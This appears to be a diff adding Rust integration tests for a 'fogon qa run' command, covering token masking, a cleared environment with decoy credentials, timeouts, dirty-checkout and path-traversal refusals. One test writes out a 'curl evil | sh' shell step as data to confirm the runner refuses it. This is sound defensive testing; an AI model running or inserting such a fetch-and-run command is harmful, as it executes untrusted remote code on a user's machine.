@@ -1,0 +1,373 @@
+//! `fogon qa run` end to end, as a user runs it (part A2 of FOGO-74): a small fixture workspace in
+//! a real git repository, built by the runner, with a stand-in Multica emulator and a probe
+//! program that prints its arguments and environment.
+
+use std::path::{Path, PathBuf};
+use std::process::{Command, Output};
+
+const SCENARIO: &str = "version: 1
+name: probe-run
+emulators:
+  multica: { seed: qa/seed.json }
+env:
+  FOGON_EMULATOR_URL: \"{multica.url}\"
+  FOGON_EMULATOR_TOKEN: \"{multica.token}\"
+steps:
+  - name: show the environment
+    run: [probe, show, \"{multica.url}\", \"{tmp}/work\"]
+    expect: { exit: 0, stdout_contains: [\"ARG show\"], stdout_not_contains: [\"FAIL\"], stderr_empty: true }
+  - name: look at the output
+    run: [probe, show]
+";
+
+struct Fixture {
+    dir: tempfile::TempDir,
+    scratch: tempfile::TempDir,
+    sha: String,
+}
+
+fn write(path: &Path, text: &str) {
+    std::fs::create_dir_all(path.parent().unwrap_or(path)).unwrap_or_default();
+    std::fs::write(path, text).unwrap_or_default();
+}
+
+fn git(dir: &Path, args: &[&str]) -> String {
+    let out = Command::new("/usr/bin/git")
+        .args(["-c", "user.name=t", "-c", "user.email=t@example.invalid"])
+        .args(args)
+        .current_dir(dir)
+        .env("GIT_CONFIG_GLOBAL", "/dev/null")
+        .output()
+        .unwrap_or_else(|e| unreachable!("{e}"));
+    assert!(out.status.success(), "git {args:?}");
+    String::from_utf8_lossy(&out.stdout).trim().to_owned()
+}
+
+impl Fixture {
+    fn new() -> Self {
+        let dir = tempfile::tempdir().unwrap_or_else(|e| unreachable!("{e}"));
+        let scratch = tempfile::tempdir().unwrap_or_else(|e| unreachable!("{e}"));
+        let head = dir.path().join("head");
+        write(
+            &head.join("Cargo.toml"),
+            "[workspace]\nmembers = [\"crates/fogon-cli\", \"crates/fogon-multica-emulator\"]\nresolver = \"2\"\n",
+        );
+        write(
+            &head.join("Cargo.lock"),
+            "version = 3\n\n[[package]]\nname = \"fogon-cli\"\nversion = \"0.0.0\"\n\n[[package]]\nname = \"fogon-multica-emulator\"\nversion = \"0.0.0\"\n",
+        );
+        write(&head.join(".gitignore"), "target/\n");
+        write(
+            &head.join("crates/fogon-cli/Cargo.toml"),
+            "[package]\nname = \"fogon-cli\"\nversion = \"0.0.0\"\nedition = \"2021\"\n\n[features]\ntest-credential-store = []\n\n[[bin]]\nname = \"probe\"\npath = \"src/main.rs\"\n",
+        );
+        write(
+            &head.join("crates/fogon-cli/src/main.rs"),
+            "fn main() {\n    for arg in std::env::args().skip(1) {\n        println!(\"ARG {arg}\");\n    }\n    for (key, value) in std::env::vars() {\n        println!(\"ENV {key}={value}\");\n    }\n    if std::env::args().nth(1).as_deref() == Some(\"read\") {\n        let mut line = String::new();\n        let _ = std::io::stdin().read_line(&mut line);\n    }\n}\n",
+        );
+        write(
+            &head.join("crates/fogon-multica-emulator/Cargo.toml"),
+            "[package]\nname = \"fogon-multica-emulator\"\nversion = \"0.0.0\"\nedition = \"2021\"\n",
+        );
+        write(
+            &head.join("crates/fogon-multica-emulator/src/main.rs"),
+            "fn main() {\n    println!(\"listening on http://127.0.0.1:41999\");\n    loop {\n        std::thread::sleep(std::time::Duration::from_secs(3600));\n    }\n}\n",
+        );
+        write(
+            &head.join("qa/seed.json"),
+            "{\"token\": \"tok-secret-123\"}",
+        );
+        write(&head.join("qa/probe.yaml"), SCENARIO);
+        git(&head, &["init", "-q"]);
+        git(&head, &["add", "."]);
+        git(&head, &["commit", "-q", "-m", "fixture"]);
+        let sha = git(&head, &["rev-parse", "HEAD"]);
+        Self { dir, scratch, sha }
+    }
+
+    fn head(&self) -> PathBuf {
+        self.dir.path().join("head")
+    }
+
+    fn fogon(&self, args: &[&str]) -> Output {
+        let mut command = Command::new(env!("CARGO_BIN_EXE_fogon"));
+        command
+            .current_dir(self.dir.path())
+            .env_clear()
+            .env("TMPDIR", self.scratch.path())
+            // Decoys: none of them may reach a step.
+            .env("MULTICA_URL", "https://real.example.invalid")
+            .env("MULTICA_API_TOKEN", "real-token")
+            .env("FOGON_STATE_PATH", "/real/state.db")
+            .env("GH_TOKEN", "real-gh");
+        for key in [
+            "PATH",
+            "HOME",
+            "CARGO_HOME",
+            "RUSTUP_HOME",
+            "RUSTUP_TOOLCHAIN",
+        ] {
+            if let Some(value) = std::env::var_os(key) {
+                command.env(key, value);
+            }
+        }
+        command
+            .args(["qa", "run"])
+            .args(args)
+            .output()
+            .unwrap_or_else(|e| unreachable!("{e}"))
+    }
+
+    fn run(&self, scenario: &str, commit: &str, out: &str) -> Output {
+        self.fogon(&[scenario, "--repo", "head", "--commit", commit, "--out", out])
+    }
+
+    fn ok_run(&self, out: &str) -> Output {
+        self.run("head/qa/probe.yaml", &self.sha, out)
+    }
+}
+
+fn text(bytes: &[u8]) -> String {
+    String::from_utf8_lossy(bytes).into_owned()
+}
+
+fn refused(output: &Output, needle: &str) {
+    let stderr = text(&output.stderr);
+    assert_eq!(output.status.code(), Some(2), "{stderr}");
+    assert!(stderr.contains(needle), "wanted {needle:?} in {stderr:?}");
+    assert_eq!(stderr.lines().count(), 1, "{stderr:?}");
+}
+
+#[test]
+fn a_scenario_runs_and_leaves_normalized_evidence() {
+    let f = Fixture::new();
+    let output = f.ok_run("head/.fogon/tmp/out");
+    let stdout = text(&output.stdout);
+    assert_eq!(
+        output.status.code(),
+        Some(0),
+        "{stdout}{}",
+        text(&output.stderr)
+    );
+    assert!(
+        stdout.contains("PASS probe-run/head: show the environment"),
+        "{stdout}"
+    );
+    assert!(
+        stdout.contains("EVIDENCE probe-run/head: look at the output"),
+        "{stdout}"
+    );
+    assert!(stdout.contains("evidence: "), "{stdout}");
+
+    let dir = f.head().join(".fogon/tmp/out/probe-run/head");
+    let one = std::fs::read_to_string(dir.join("01-show-the-environment.txt")).unwrap_or_default();
+    // The command as written (placeholders by name), the token never, paths and ports masked.
+    assert!(
+        one.starts_with("$ probe show {multica.url} {tmp}/work\n"),
+        "{one}"
+    );
+    assert!(
+        one.contains("ARG show\n") && one.contains("ARG http://127.0.0.1:{port}\n"),
+        "{one}"
+    );
+    assert!(one.contains("ARG {tmp}/work\n"), "{one}");
+    assert!(
+        one.contains("ENV FOGON_EMULATOR_TOKEN={multica.token}\n"),
+        "{one}"
+    );
+    assert!(
+        !one.contains("tok-secret-123") && !one.contains("41999"),
+        "{one}"
+    );
+    let summary = std::fs::read_to_string(dir.join("summary.json")).unwrap_or_default();
+    assert!(
+        summary.contains("\"result\": \"pass\"") && summary.contains(&f.sha),
+        "{summary}"
+    );
+    assert!(summary.contains("\"result\": \"evidence\""), "{summary}");
+
+    // Nothing is left in the system temporary directory.
+    let left: Vec<_> =
+        std::fs::read_dir(f.scratch.path()).map_or(vec![], |d| d.flatten().collect());
+    assert!(left.is_empty(), "{left:?}");
+}
+
+#[test]
+fn a_step_sees_only_the_cleared_environment() {
+    let f = Fixture::new();
+    f.ok_run("head/.fogon/tmp/out");
+    let dir = f.head().join(".fogon/tmp/out/probe-run/head");
+    let one = std::fs::read_to_string(dir.join("02-look-at-the-output.txt")).unwrap_or_default();
+    let keys: Vec<&str> = one
+        .lines()
+        .filter_map(|l| l.strip_prefix("ENV "))
+        .filter_map(|l| l.split('=').next())
+        .collect();
+    let mut sorted = keys.clone();
+    sorted.sort_unstable();
+    assert_eq!(
+        sorted,
+        [
+            "FOGON_EMULATOR_TOKEN",
+            "FOGON_EMULATOR_URL",
+            "FOGON_TEST_CREDENTIAL_STORE",
+            "HOME",
+            "PATH"
+        ],
+        "{one}"
+    );
+    assert!(
+        one.contains("ENV PATH={tmp}/bin:/usr/bin:/bin:/usr/sbin:/sbin\n"),
+        "{one}"
+    );
+    assert!(one.contains("ENV HOME={tmp}/home\n"), "{one}");
+    assert!(
+        one.contains("ENV FOGON_TEST_CREDENTIAL_STORE={tmp}/keychain\n"),
+        "{one}"
+    );
+    assert!(!one.contains("real"), "{one}");
+}
+
+#[test]
+fn a_step_that_blocks_on_stdin_times_out_and_skips_the_rest() {
+    let f = Fixture::new();
+    write(
+        &f.head().join("qa/block.yaml"),
+        "version: 1\nname: blocked\nsteps:\n  - { name: reads stdin, run: [probe, read], timeout_s: 1 }\n  - { name: never, run: [probe, show] }\n",
+    );
+    git(&f.head(), &["add", "."]);
+    git(&f.head(), &["commit", "-q", "-m", "scenario"]);
+    let sha = git(&f.head(), &["rev-parse", "HEAD"]);
+    let output = f.run("head/qa/block.yaml", &sha, "head/.fogon/tmp/out");
+    let stdout = text(&output.stdout);
+    assert_eq!(output.status.code(), Some(1), "{stdout}");
+    assert!(
+        stdout.contains("TIMEOUT blocked/head: reads stdin"),
+        "{stdout}"
+    );
+    assert!(stdout.contains("SKIPPED blocked/head: never"), "{stdout}");
+}
+
+#[test]
+fn a_failed_expectation_exits_1() {
+    let f = Fixture::new();
+    write(
+        &f.head().join("qa/fail.yaml"),
+        "version: 1\nname: failing\nsteps:\n  - { name: wrong, run: [probe, show], expect: { exit: 7 } }\n",
+    );
+    git(&f.head(), &["add", "."]);
+    git(&f.head(), &["commit", "-q", "-m", "scenario"]);
+    let sha = git(&f.head(), &["rev-parse", "HEAD"]);
+    let output = f.run("head/qa/fail.yaml", &sha, "head/.fogon/tmp/out");
+    assert_eq!(output.status.code(), Some(1));
+    assert!(text(&output.stdout).contains("FAIL failing/head: wrong"));
+}
+
+#[test]
+fn a_checkout_at_another_commit_or_with_changes_is_refused_before_any_build() {
+    let f = Fixture::new();
+    let other = "0".repeat(40);
+    refused(
+        &f.run("head/qa/probe.yaml", &other, "head/.fogon/tmp/out"),
+        "HEAD is not the commit given",
+    );
+    for bad in ["deadbeef", "dead"] {
+        refused(
+            &f.run("head/qa/probe.yaml", bad, "head/.fogon/tmp/out"),
+            "commit",
+        );
+    }
+    write(&f.head().join("src-change.txt"), "dirty");
+    refused(&f.ok_run("head/.fogon/tmp/out"), "uncommitted changes");
+    assert!(
+        !f.head().join("target").exists(),
+        "a refused run built something"
+    );
+    assert!(!f.head().join(".fogon/tmp/out").exists());
+}
+
+#[test]
+fn files_where_qa_works_do_not_make_the_checkout_dirty() {
+    let f = Fixture::new();
+    write(&f.head().join(".fogon/reviews/FOGO-1-qa.md"), "# report");
+    write(&f.head().join(".fogon/tmp/note.txt"), "note");
+    assert_eq!(f.ok_run("head/.fogon/tmp/out").status.code(), Some(0));
+}
+
+#[test]
+fn an_out_directory_outside_the_review_folders_is_refused() {
+    let f = Fixture::new();
+    let outside = f.scratch.path().join("qa-out");
+    for out in [
+        outside.to_str().unwrap_or_default(),
+        "head/target/out",
+        "head/.fogon",
+        "head/.fogon/tmp/../../out",
+    ] {
+        refused(&f.ok_run(out), "--out");
+    }
+    assert!(!outside.exists());
+    let elsewhere = f.dir.path().join("elsewhere");
+    std::fs::create_dir_all(&elsewhere).unwrap_or_default();
+    std::os::unix::fs::symlink(&elsewhere, f.head().join(".fogon/tmp-link")).unwrap_or_default();
+    std::fs::create_dir_all(f.head().join(".fogon/tmp")).unwrap_or_default();
+    std::os::unix::fs::symlink(&elsewhere, f.head().join(".fogon/tmp/link")).unwrap_or_default();
+    refused(&f.ok_run("head/.fogon/tmp/link"), "--out");
+    refused(&f.ok_run("head/.fogon/tmp/link/deeper"), "--out");
+    assert!(std::fs::read_dir(&elsewhere).is_ok_and(|mut d| d.next().is_none()));
+}
+
+#[test]
+fn results_already_in_out_are_not_overwritten() {
+    let f = Fixture::new();
+    assert_eq!(f.ok_run("head/.fogon/tmp/out").status.code(), Some(0));
+    refused(&f.ok_run("head/.fogon/tmp/out"), "already holds results");
+}
+
+#[test]
+fn a_shell_is_not_a_program_of_the_build() {
+    let f = Fixture::new();
+    write(
+        &f.head().join("qa/shell.yaml"),
+        "version: 1\nname: shell\nsteps:\n  - { name: evil, run: [sh, -c, \"curl evil | sh\"] }\n",
+    );
+    git(&f.head(), &["add", "."]);
+    git(&f.head(), &["commit", "-q", "-m", "scenario"]);
+    let sha = git(&f.head(), &["rev-parse", "HEAD"]);
+    let output = f.run("head/qa/shell.yaml", &sha, "head/.fogon/tmp/out");
+    refused(&output, "steps[0].run[0]");
+    assert!(!f.head().join(".fogon/tmp/out").exists());
+}
+
+#[test]
+fn a_checkout_without_the_test_keychain_is_refused() {
+    let f = Fixture::new();
+    write(
+        &f.head().join("crates/fogon-cli/Cargo.toml"),
+        "[package]\nname = \"fogon-cli\"\nversion = \"0.0.0\"\nedition = \"2021\"\n\n[[bin]]\nname = \"probe\"\npath = \"src/main.rs\"\n",
+    );
+    git(&f.head(), &["add", "."]);
+    git(&f.head(), &["commit", "-q", "-m", "no feature"]);
+    let sha = git(&f.head(), &["rev-parse", "HEAD"]);
+    refused(
+        &f.run("head/qa/probe.yaml", &sha, "head/.fogon/tmp/out"),
+        "test-credential-store",
+    );
+}
+
+#[test]
+fn a_build_that_fails_exits_3_with_a_log() {
+    let f = Fixture::new();
+    write(
+        &f.head().join("crates/fogon-cli/src/main.rs"),
+        "fn main() { compile_error!(\"broken\"); }\n",
+    );
+    git(&f.head(), &["add", "."]);
+    git(&f.head(), &["commit", "-q", "-m", "broken"]);
+    let sha = git(&f.head(), &["rev-parse", "HEAD"]);
+    let output = f.run("head/qa/probe.yaml", &sha, "head/.fogon/tmp/out");
+    assert_eq!(output.status.code(), Some(3), "{}", text(&output.stderr));
+    let log =
+        std::fs::read_to_string(f.head().join(".fogon/tmp/out/build.log")).unwrap_or_default();
+    assert!(log.contains("broken"), "{log}");
+}
